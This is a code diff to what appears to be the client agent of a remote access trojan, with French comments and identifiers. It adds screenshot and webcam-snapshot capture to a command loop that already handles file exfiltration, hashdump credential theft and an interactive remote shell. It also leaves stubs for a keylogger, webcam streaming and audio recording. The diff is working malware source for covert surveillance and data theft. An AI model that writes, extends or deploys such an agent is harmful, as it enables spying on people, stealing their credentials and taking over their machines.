@@ -14,6 +14,7 @@ from common.protocol import (
     read_file_bytes,
 )
 from client.controller import get_network_config, search_file, run_shell, get_agent_help, hashdump
+from client.capture import take_screenshot, webcam_snapshot
 
 
 def main() -> None:
@@ -48,32 +49,69 @@ def executive_loop():
         if type_msg == TYPE_TEXT:
             cmd = data_msg.decode(FORMAT).split(" ")
             if cmd[0] == "help":
-                send_message(connection, TYPE_TEXT, get_agent_help().encode(FORMAT))
+                try:
+                    send_message(connection, TYPE_TEXT, get_agent_help().encode(FORMAT))
+                except Exception as err:
+                    send_message(connection, TYPE_ERROR, f"Erreur:{err}".encode(FORMAT))
             elif cmd[0] == "shutdown":
-                send_message(connection, TYPE_TEXT, DISCONNECT_MESSAGE.encode(FORMAT))
-                connection.close()
-                break
+                try:
+                    send_message(connection, TYPE_TEXT, DISCONNECT_MESSAGE.encode(FORMAT))
+                    connection.close()
+                    break
+                except Exception as err:
+                    send_message(connection, TYPE_ERROR, f"Erreur:{err}".encode(FORMAT))
             elif len(cmd) == 2 and cmd[0] == "download":
                 try:
                     chemin = Path(cmd[1])
                     file_data = read_file_bytes(str(chemin))
                     send_message(connection, f"{TYPE_FILE}:download/{chemin.name}", file_data)
-                except FileNotFoundError as err:
+                except Exception as err:
                     send_message(connection, TYPE_ERROR, f"Erreur:{err}".encode(FORMAT))
 
             elif len(cmd) == 3 and cmd[0] == "upload":
-                src = cmd[1]
-                dst = cmd[2]
-                send_message(connection, TYPE_TEXT, f"{TYPE_FILE}:{src}:{dst}".encode(FORMAT))
+                try:
+                    src = cmd[1]
+                    dst = cmd[2]
+                    send_message(connection, TYPE_TEXT, f"{TYPE_FILE}:{src}:{dst}".encode(FORMAT))
+                except Exception as err:
+                    send_message(connection, TYPE_ERROR, f"Erreur:{err}".encode(FORMAT))
             elif cmd[0] == "ipconfig":
-                send_message(connection, TYPE_TEXT, get_network_config().encode(FORMAT))
+                try:
+                    send_message(connection, TYPE_TEXT, get_network_config().encode(FORMAT))
+                except Exception as err:
+                    send_message(connection, TYPE_ERROR, f"Erreur:{err}".encode(FORMAT))
             elif len(cmd) >= 2 and cmd[0] == "search":
-                send_message(connection, TYPE_TEXT, search_file(" ".join(cmd[1:])).encode(FORMAT))
+                try:
+                    send_message(connection, TYPE_TEXT, search_file(" ".join(cmd[1:])).encode(FORMAT))
+                except Exception as err:
+                    send_message(connection, TYPE_ERROR, f"Erreur:{err}".encode(FORMAT))
             elif cmd[0] == "hashdump":
-                msg_type, data = hashdump()
-                send_message(connection, msg_type, data)
+                try:
+                    msg_type, data = hashdump()
+                    send_message(connection, msg_type, data)
+                except Exception as err:
+                    send_message(connection, TYPE_ERROR, f"Erreur:{err}".encode(FORMAT))
             elif cmd[0] == "shell":
-                run_shell(connection)
+                try:
+                    run_shell(connection)
+                except Exception as err:
+                    send_message(connection, TYPE_ERROR, f"Erreur:{err}".encode(FORMAT))
+            elif cmd[0] == "screenshoot":
+                try:
+                    send_message(connection, TYPE_IMAGE, take_screenshot())
+                except Exception as err:
+                    send_message(connection, TYPE_ERROR, f"Erreur:{err}".encode(FORMAT))
+            elif cmd[0] == "keylogger":
+                pass
+            elif cmd[0] == "webcam_snapshot":
+                try:
+                    send_message(connection, TYPE_IMAGE, webcam_snapshot())
+                except Exception as err:
+                    send_message(connection, TYPE_ERROR, f"Erreur:{err}".encode(FORMAT))
+            elif cmd[0] == "webcam_stream":
+                pass
+            elif cmd[0] == "record_audio":
+                pass
             elif cmd[0] == "":
                 send_message(connection, TYPE_TEXT, "".encode(FORMAT))
 
